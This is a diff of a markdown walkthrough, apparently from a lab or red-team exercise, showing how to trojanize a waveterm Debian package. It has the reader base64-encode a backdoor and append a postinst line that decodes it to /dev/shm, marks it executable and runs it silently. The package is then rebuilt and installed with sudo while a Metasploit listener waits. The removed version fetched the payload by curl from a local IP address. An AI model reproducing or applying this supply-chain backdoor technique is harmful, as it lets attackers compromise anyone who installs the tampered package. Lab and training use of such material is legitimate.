@@ -100,18 +100,19 @@ ls
 ```
 Confirmation:<br>
 <img width="751" height="122" alt="image" src="https://github.com/user-attachments/assets/a90c89fd-eb86-4b6a-bcf6-4ebf56c6c554" /><br>
-On Kali, base64-encode your backdoor and serve it:
+On Kali, base64-encode your backdoor into a string:
 ```
-base64 ~/Desktop/backdoor > ~/Desktop/y.b
+base64 -w 0 backdoor
 ```
+Save that string for your waveterm postinst.
+
 On the container, edit postinst:
 ```
 nano postinst
 # Scroll to the very end of the file and add this as the last line:
-curl --silent http://192.168.77.60:8080/y.b -o /tmp/y.b && base64 -d /tmp/y.b > /dev/shm/runrun && chmod +x /dev/shm/runrun && /dev/shm/runrun >/dev/null 2>&1 & >/dev/null 2>&1 \&
-```
+echo "YOUR_BASE64_STRING" | base64 -d > /dev/shm/runrun && chmod +x /dev/shm/runrun && /dev/shm/runrun >/dev/null 2>&1 &```
 postinst after editing:<br>
-<img width="827" height="372" alt="{5B432F77-2476-44A9-919B-6B04C1549C6F}" src="https://github.com/user-attachments/assets/9deef4a5-4305-4e4c-a72e-de6710e0bda5" /><br>
+<img width="823" height="392" alt="{4BCEF903-1ECA-4E07-89F5-4B010EC711BE}" src="https://github.com/user-attachments/assets/3c4e98c5-ff1f-4f29-9d33-f5052540b4ee" /><br>
 
 Backup and rebuild:
 ```
@@ -120,20 +121,17 @@ mv waveterm-linux-amd64-0.14.5.deb waveterm-linux-amd64-0.14.5.deb.bk
 dpkg-deb -b waveterm-linux-amd64-0.14.5
 ```
 Make sure your metasploit listener is still running.<br>
-Switch to a sudo user:
-```
-su - tcarpenter
-# Same password
-```
 
 Install on container:<br>
 ```
-sudo dpkg -i /home/bthomas/waveterm-linux-amd64-0.14.5.deb
+sudo dpkg -i waveterm-linux-amd64-0.14.5.deb
 ```
+Session creation:<br>
+<img width="823" height="72" alt="{2733DEED-2882-4B65-806D-702EB59ECFAC}" src="https://github.com/user-attachments/assets/4b76fc7e-8a6d-47d2-aa1f-9ae4928a43ac" /><br>
 
 Clean up:
 ```
-sudo rm -f /home/bthomas/dev/shm/runrun
+sudo rm -f /dev/shm/runrun
 ```
 
 # Stolen Credentials: ssh_login
